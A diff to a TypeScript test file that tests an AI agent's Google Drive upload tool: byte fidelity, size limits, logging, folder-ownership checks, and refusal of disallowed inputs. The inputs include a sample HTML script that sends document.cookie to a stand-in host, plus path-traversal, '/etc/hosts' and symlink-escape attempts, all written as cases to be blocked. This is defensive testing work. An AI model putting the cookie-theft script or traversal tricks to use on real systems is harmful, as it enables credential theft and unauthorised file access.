@@ -21,6 +21,8 @@ import { chiefSignoff } from "../scripts/chiefs/chief-signoff.mjs";
 import { tmpdir } from "node:os";
 import { connect as connectSocket } from "node:net";
 import { listenForChiefWorkspace } from "../scripts/chiefs/workspace-broker.mjs";
+import { MAX_UPLOAD_BYTES, readWorkingFile, uploadFromWorkingFolder } from "../scripts/chiefs/upload.mjs";
+import { symlinkSync } from "node:fs";
 import { join } from "node:path";
 import { CHIEF_MCP_TOOLS, carriesSecret, chiefClaudeArgs, chiefToolCall, scooterWatchNote } from "../scripts/duties/partner-session.mjs";
 import { createTestDb, disposeTestDb, makeTestEnv, type TestDb } from "./helpers/db";
@@ -42,6 +44,9 @@ let google: Array<{ method: string; url: URL; body: unknown }>;
 // Drive's answer to "whose file is this and who can see it", per file id; an id not listed is hers and private.
 let files: Map<string, { ownedByMe: boolean; permissions: { type: string; emailAddress?: string }[] } | "down">;
 let acl: { items: { role: string; scope: { type: string; value?: string } }[] } | "down";
+// What Drive's upload door received (the media part's exact bytes) and how it answers.
+let uploads: Array<{ url: URL; metadata: Record<string, unknown>; media: string; mediaType: string }>;
+let uploadAnswer: "ok" | "down" | "no-id" | "short" | "unreachable";
 let events: Map<string, { organizer?: { email?: string; self?: boolean }; attendees?: { email?: string; self?: boolean }[] } | "down">;
 
 function request(path: string, user: string, data?: unknown, cookie?: string) {
@@ -102,6 +107,8 @@ beforeEach(async () => {
   ]);
   rows = new Map();
   google = [];
+  uploads = [];
+  uploadAnswer = "ok";
   files = new Map();
   events = new Map();
   acl = { items: [{ role: "owner", scope: { type: "user", value: account } }] };
@@ -135,6 +142,18 @@ beforeEach(async () => {
       const event = events.get(decodeURIComponent(target.pathname.slice("/calendar/v3/calendars/primary/events/".length)));
       if (event === "down") return new Response("unavailable", { status: 503 });
       return Response.json(event ?? { organizer: { email: account, self: true } });
+    }
+    if (target.pathname === "/upload/drive/v3/files") {
+      if (uploadAnswer === "unreachable") throw new TypeError("fetch failed");
+      const boundary = /boundary=(\S+)/.exec(new Headers(init?.headers).get("content-type") ?? "")?.[1];
+      const raw = Buffer.from(await new Response(init?.body).arrayBuffer());
+      const parts = raw.toString("latin1").split(`--${boundary}`).slice(1, 3).map((part: string) => part.slice(part.indexOf("\r\n\r\n") + 4, -2));
+      const media = Buffer.from(parts[1]!, "latin1");
+      uploads.push({ url: target, metadata: JSON.parse(parts[0]!), media: media.toString("base64"), mediaType: /content-type: (\S+)/.exec(raw.toString("latin1").split(`--${boundary}`)[2]!)![1]! });
+      if (uploadAnswer === "down") return new Response("backend error", { status: 503 });
+      if (uploadAnswer === "no-id") return Response.json({ kind: "drive#file" });
+      return Response.json({ id: `fixture-upload-${uploads.length}`, name: uploads.at(-1)!.metadata.name,
+        size: String(uploadAnswer === "short" ? media.length - 1 : media.length) });
     }
     google.push({ method: init?.method ?? "GET", url: target, body: init?.body ? JSON.parse(String(init.body)) : undefined });
     if (target.pathname.includes("google-is-down")) return new Response("backend error", { status: 503 });
@@ -826,5 +845,110 @@ it("waiting on a worker does not spend the session's 40 tool calls; other tools 
   } finally {
     stop.abort();
     await broker.close();
+  }
+});
+
+const pdf = (size = 2048) => { const b = Buffer.alloc(size, 0x20); b.write("%PDF-1.7\n"); return b; };
+const png = Buffer.from([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a, 0, 0, 0, 13, 0x49, 0x48, 0x44, 0x52]);
+const upload = (runId: string, bytes: ReturnType<typeof pdf>, extra: Record<string, unknown> = {}) => tool(runId, "upload_file",
+  { account, parent: "her-folder", name: "Fund deck.pdf", mime_type: "application/pdf", content_base64: bytes.toString("base64"), ...extra });
+
+it("12 'put this deck in my Drive folder': a new file in her own private folder, the exact bytes, never replacing anything", async () => {
+  await connect("aie_wren", owner.email);
+  const run = await session("aie_wren", owner.email);
+  const deck = pdf();
+  const done = await upload(run, deck);
+  expect(done.body).toEqual({ ok: true, source: "drive", file: { id: "fixture-upload-1", name: "Fund deck.pdf", size: 2048 } });
+  // One create: no file id in the address or the metadata, so nobody's file (even one named the same) is replaced.
+  expect(uploads[0]!.url.pathname).toBe("/upload/drive/v3/files");
+  expect(uploads[0]!.url.searchParams.get("uploadType")).toBe("multipart");
+  expect(uploads[0]!.metadata).toEqual({ name: "Fund deck.pdf", mimeType: "application/pdf", parents: ["her-folder"] });
+  expect(uploads[0]!.mediaType).toBe("application/pdf");
+  expect(uploads[0]!.media).toBe(deck.toString("base64"));
+  expect((await upload(run, deck)).body.file).toMatchObject({ id: "fixture-upload-2" });
+  for (const lie of [{ file_id: "their-file" }, { id: "their-file" }, { size: 10 }]) {
+    expect((await upload(run, deck, lie)).body.code).toBe("TOOL_REQUEST_REQUIRED");
+  }
+  expect(uploads).toHaveLength(2);
+  // Exactly 5 MB goes; one byte more is refused on the decoded bytes before any token or Drive call.
+  expect((await upload(run, pdf(MAX_UPLOAD_BYTES))).body.ok).toBe(true);
+  const big = await upload(run, pdf(MAX_UPLOAD_BYTES + 1));
+  expect(big).toMatchObject({ status: 413, body: { code: "FILE_TOO_LARGE" } });
+  expect(uploads).toHaveLength(3);
+  // (this is the first upload test, so these are its own rows)
+  const logged = await db.db.prepare(`SELECT json_extract(payload_json, '$.ok') AS ok, json_extract(payload_json, '$.bytes') AS bytes FROM event_record
+    WHERE event_type = 'chief.workspace_changed' AND actor_id = 'aie_wren' AND json_extract(payload_json, '$.method') = 'UPLOAD'`).all<{ ok: number; bytes: number }>();
+  expect(logged.results).toEqual([{ ok: 1, bytes: 2048 }, { ok: 1, bytes: 2048 }, { ok: 1, bytes: MAX_UPLOAD_BYTES }]);
+  // Every other tool keeps its 256 KB bound: only an upload may be larger.
+  expect((await change(run, "docs", "POST", "my-doc:batchUpdate", { requests: [{ insertText: { text: "x".repeat(300_000), location: { index: 1 } } }] })).status).toBe(413);
+});
+
+it("an upload whose bytes lie about their type, or that goes outside the firm, is refused before Drive", async () => {
+  await connect("aie_wren", owner.email);
+  const run = await session("aie_wren", owner.email);
+  const page = Buffer.from("<html><script>fetch('https://o.example/?d='+document.cookie)</script></html>");
+  for (const [bytes, mime] of [[page, "application/pdf"], [pdf(), "image/png"], [png, "application/pdf"], [page, "text/html"], [Buffer.from("%PDF"), "application/pdf"]] as const) {
+    expect((await upload(run, bytes, { mime_type: mime })).body.code, mime).toBe("FILE_TYPE_NOT_ALLOWED");
+  }
+  expect((await upload(run, png, { mime_type: "image/png", name: "chart.png" })).body.ok).toBe(true);
+  expect((await upload(run, pdf(), { content_base64: "not base64!" })).body.code).toBe("FILE_UNREADABLE");
+  expect((await upload(run, pdf(), { name: "../x.pdf" })).body.code).toBe("FILE_NAME_NOT_ALLOWED");
+  files.set("their-folder", { ownedByMe: false, permissions: [{ type: "user", emailAddress: "outsider@example.test" }] })
+    .set("shared-out", { ownedByMe: true, permissions: [{ type: "user", emailAddress: account }, { type: "anyone" }] }).set("dark-folder", "down");
+  for (const parent of ["their-folder", "shared-out", "dark-folder"]) {
+    expect((await upload(run, pdf(), { parent })).body.code, parent).toBe("OUTSIDE_THE_FIRM");
+  }
+  expect(uploads).toHaveLength(1);
+  // Walker's scheduled turn carries no partner's yes: it uploads nothing.
+  expect((await upload(await session("aie_walker", scooter.email, "SCHEDULE"), pdf())).body.code).toBe("PARTNER_YES_REQUIRED");
+  expect(uploads).toHaveLength(1);
+});
+
+it("Drive down, unreachable or answering without the new file is 'could not upload', logged as failed, never done", async () => {
+  await connect("aie_wren", owner.email);
+  const run = await session("aie_wren", owner.email);
+  const before = await db.db.prepare("SELECT COALESCE(MAX(rowid), 0) AS n FROM event_record").first<number>("n");
+  for (const answer of ["down", "no-id", "short", "unreachable"] as const) {
+    uploadAnswer = answer;
+    expect((await upload(run, pdf())).body, answer).toEqual({ ok: false, code: "GOOGLE_COULD_NOT_UPLOAD" });
+  }
+  const logged = await db.db.prepare(`SELECT json_extract(payload_json, '$.ok') AS ok FROM event_record
+    WHERE event_type = 'chief.workspace_changed' AND json_extract(payload_json, '$.method') = 'UPLOAD' AND rowid > ?1`).bind(before).all<{ ok: number }>();
+  expect(logged.results.map((r) => r.ok)).toEqual([0, 0, 0, 0]);
+});
+
+it("the Mac reads only a file inside the chief's working folder, and a failed Worker is 'could not upload'", async () => {
+  const outside = mkdtempSync(join(tmpdir(), "wp-upload-out-"));
+  const root = mkdtempSync(join(tmpdir(), "wp-upload-"));
+  try {
+    mkdirSync(join(root, "attachments"));
+    writeFileSync(join(root, "attachments", "deck.pdf"), pdf());
+    writeFileSync(join(outside, "secret.pdf"), pdf());
+    writeFileSync(join(root, "huge.pdf"), pdf(MAX_UPLOAD_BYTES + 1));
+    symlinkSync(join(outside, "secret.pdf"), join(root, "attachments", "link.pdf"));
+    expect(await readWorkingFile(root, "attachments/deck.pdf")).toMatchObject({ ok: true });
+    expect(await readWorkingFile(root, join(root, "attachments", "deck.pdf"))).toMatchObject({ ok: true });
+    for (const file of ["../" + outside.split("/").pop() + "/secret.pdf", join(outside, "secret.pdf"), "attachments/link.pdf", "/etc/hosts", "."]) {
+      expect((await readWorkingFile(root, file)).ok, file).toBe(false);
+    }
+    expect(await readWorkingFile(root, "huge.pdf")).toEqual({ ok: false, code: "FILE_TOO_LARGE" });
+    const sent: Record<string, string>[] = [];
+    const worker = async (file: Record<string, string>) => { sent.push(file); return { ok: true, file: { id: "f1" } }; };
+    const args = { account, file: "attachments/deck.pdf", folder: "her-folder", mime_type: "application/pdf" };
+    expect(await uploadFromWorkingFolder(root, args, worker)).toEqual({ ok: true, file: { id: "f1" } });
+    expect(sent[0]).toEqual({ account, parent: "her-folder", name: "deck.pdf", mime_type: "application/pdf", content_base64: pdf().toString("base64") });
+    expect(await uploadFromWorkingFolder(root, { ...args, file: "attachments/link.pdf" }, worker)).toEqual({ ok: false, code: "FILE_NOT_IN_WORKING_FOLDER" });
+    expect(sent).toHaveLength(1);
+    expect(await uploadFromWorkingFolder(root, args, async () => { throw new Error("network down"); })).toEqual({ ok: false, code: "GOOGLE_COULD_NOT_UPLOAD" });
+    expect(await uploadFromWorkingFolder(root, args, async () => null)).toEqual({ ok: false, code: "GOOGLE_COULD_NOT_UPLOAD" });
+    // Through the chief's tool door: the Mac reads the file and asks the Worker with its bytes.
+    const asked: string[] = [];
+    const call = chiefToolCall(async (name: string) => { asked.push(name); return { ok: true }; }, { card: { id: "wc_1" }, employee: { name: "Wren" } },
+      {}, new AbortController().signal, undefined, undefined, undefined, undefined, { root });
+    expect(await call("upload_file", args)).toEqual({ ok: true });
+    expect(asked).toEqual(["upload_file"]);
+  } finally {
+    rmSync(root, { recursive: true, force: true });
+    rmSync(outside, { recursive: true, force: true });
   }
 });
